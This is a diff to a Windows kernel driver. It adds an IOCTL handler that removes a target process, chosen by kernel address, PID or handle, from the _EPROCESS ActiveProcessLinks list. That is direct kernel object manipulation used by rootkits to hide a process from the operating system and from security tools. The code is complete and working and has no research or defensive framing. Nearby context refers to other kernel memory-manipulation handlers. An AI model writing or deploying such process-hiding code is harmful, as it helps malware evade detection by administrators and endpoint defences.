@@ -1336,6 +1336,125 @@ NTSTATUS HandleBindUnbindUserPte(PBIND_USER_PTE_REQUEST Req, BOOLEAN IsRestore) 
 }
 
 // -------------------------------------------------------------------------
+// 21. Unlink _EPROCESS ActiveProcessLinks by EPROCESS VA + Offset
+// -------------------------------------------------------------------------
+
+static NTSTATUS ResolveTargetEprocess(
+    _In_ const UNLINK_EPROCESS_REQUEST* Req,
+    _Out_ PEPROCESS* OutProcess,
+    _Out_ BOOLEAN* NeedsDereference
+) {
+    *OutProcess = nullptr;
+    *NeedsDereference = FALSE;
+
+    switch (Req->Mode) {
+    case UNLINK_BY_EPROCESS_VA: {
+        if (Req->EprocessAddress == 0 || Req->EprocessAddress < (ULONG_PTR)MmSystemRangeStart) {
+            return STATUS_INVALID_ADDRESS;
+        }
+        *OutProcess = (PEPROCESS)(ULONG_PTR)Req->EprocessAddress;
+        return STATUS_SUCCESS;
+    }
+    case UNLINK_BY_PID: {
+        if (Req->TargetPid == 0) {
+            return STATUS_INVALID_PARAMETER;
+        }
+        PEPROCESS proc = nullptr;
+        NTSTATUS st = PsLookupProcessByProcessId((HANDLE)(ULONG_PTR)Req->TargetPid, &proc);
+        if (!NT_SUCCESS(st) || !proc) {
+            return NT_SUCCESS(st) ? STATUS_NOT_FOUND : st;
+        }
+        *OutProcess = proc;
+        *NeedsDereference = TRUE;
+        return STATUS_SUCCESS;
+    }
+    case UNLINK_BY_HANDLE: {
+        if (Req->ProcessHandle == 0) {
+            return STATUS_INVALID_PARAMETER;
+        }
+        PEPROCESS proc = nullptr;
+        NTSTATUS st = ObReferenceObjectByHandle(
+            (HANDLE)(ULONG_PTR)Req->ProcessHandle,
+            0,
+            *PsProcessType,
+            ExGetPreviousMode(),
+            (PVOID*)&proc,
+            nullptr
+        );
+        if (!NT_SUCCESS(st) || !proc) {
+            return NT_SUCCESS(st) ? STATUS_INVALID_HANDLE : st;
+        }
+        *OutProcess = proc;
+        *NeedsDereference = TRUE;
+        return STATUS_SUCCESS;
+    }
+    default:
+        return STATUS_INVALID_PARAMETER;
+    }
+}
+
+NTSTATUS HandleUnlinkEprocess(PUNLINK_EPROCESS_REQUEST Req) {
+    if (!Req) return STATUS_INVALID_PARAMETER;
+    Req->InternalStatus = STATUS_INVALID_PARAMETER;
+
+    if (Req->ActiveProcessLinksOff == 0 || Req->ActiveProcessLinksOff > 0x2000) {
+        return STATUS_INVALID_PARAMETER;
+    }
+
+    PEPROCESS targetProcess = nullptr;
+    BOOLEAN shouldDereference = FALSE;
+    NTSTATUS resolveStatus = ResolveTargetEprocess(Req, &targetProcess, &shouldDereference);
+    if (!NT_SUCCESS(resolveStatus) || !targetProcess) {
+        Req->InternalStatus = resolveStatus;
+        return resolveStatus;
+    }
+
+    PUCHAR entryAddr = (PUCHAR)targetProcess + Req->ActiveProcessLinksOff;
+
+    if ((ULONG_PTR)entryAddr < (ULONG_PTR)MmSystemRangeStart ||
+        !MmIsAddressValid(targetProcess) ||
+        !MmIsAddressValid(entryAddr) ||
+        !MmIsAddressValid(entryAddr + sizeof(PVOID))) {
+        if (shouldDereference) ObDereferenceObject(targetProcess);
+        Req->InternalStatus = STATUS_ACCESS_VIOLATION;
+        return STATUS_ACCESS_VIOLATION;
+    }
+
+    __try {
+        PLIST_ENTRY entry = (PLIST_ENTRY)entryAddr;
+        PLIST_ENTRY flink = entry->Flink;
+        PLIST_ENTRY blink = entry->Blink;
+
+        if (!flink || !blink ||
+            (ULONG_PTR)flink < (ULONG_PTR)MmSystemRangeStart ||
+            (ULONG_PTR)blink < (ULONG_PTR)MmSystemRangeStart ||
+            !MmIsAddressValid(flink) ||
+            !MmIsAddressValid(blink)) {
+            if (shouldDereference) ObDereferenceObject(targetProcess);
+            Req->InternalStatus = STATUS_INVALID_ADDRESS;
+            return STATUS_INVALID_ADDRESS;
+        }
+
+        flink->Blink = blink;
+        blink->Flink = flink;
+
+        entry->Flink = entry;
+        entry->Blink = entry;
+
+        MemoryBarrier();
+        if (shouldDereference) ObDereferenceObject(targetProcess);
+        Req->InternalStatus = STATUS_SUCCESS;
+        return STATUS_SUCCESS;
+    }
+    __except (EXCEPTION_EXECUTE_HANDLER) {
+        NTSTATUS exCode = GetExceptionCode();
+        if (shouldDereference) ObDereferenceObject(targetProcess);
+        Req->InternalStatus = exCode;
+        return exCode;
+    }
+}
+
+// -------------------------------------------------------------------------
 // IRP Dispatchers & DriverEntry
 // -------------------------------------------------------------------------
 NTSTATUS DispatchCreateClose(PDEVICE_OBJECT DeviceObject, PIRP Irp) {
@@ -1357,7 +1476,16 @@ NTSTATUS DispatchDeviceControl(PDEVICE_OBJECT DeviceObject, PIRP Irp) {
     ULONG outLen = stack->Parameters.DeviceIoControl.OutputBufferLength;
     PVOID sysBuf = Irp->AssociatedIrp.SystemBuffer;
 
-    switch (code) {
+switch (code) {
+    case IOCTL_UNLINK_EPROCESS:
+    if (inLen >= sizeof(UNLINK_EPROCESS_REQUEST) && outLen >= sizeof(UNLINK_EPROCESS_REQUEST)) {
+        status = HandleUnlinkEprocess((PUNLINK_EPROCESS_REQUEST)sysBuf);
+        if (NT_SUCCESS(status)) info = sizeof(UNLINK_EPROCESS_REQUEST);
+    }
+    else {
+        status = STATUS_BUFFER_TOO_SMALL;
+    }
+    break;
     case IOCTL_BIND_USER_PTE:
         if (inLen >= sizeof(BIND_USER_PTE_REQUEST) && outLen >= sizeof(BIND_USER_PTE_REQUEST)) {
             status = HandleBindUnbindUserPte((PBIND_USER_PTE_REQUEST)sysBuf, FALSE);
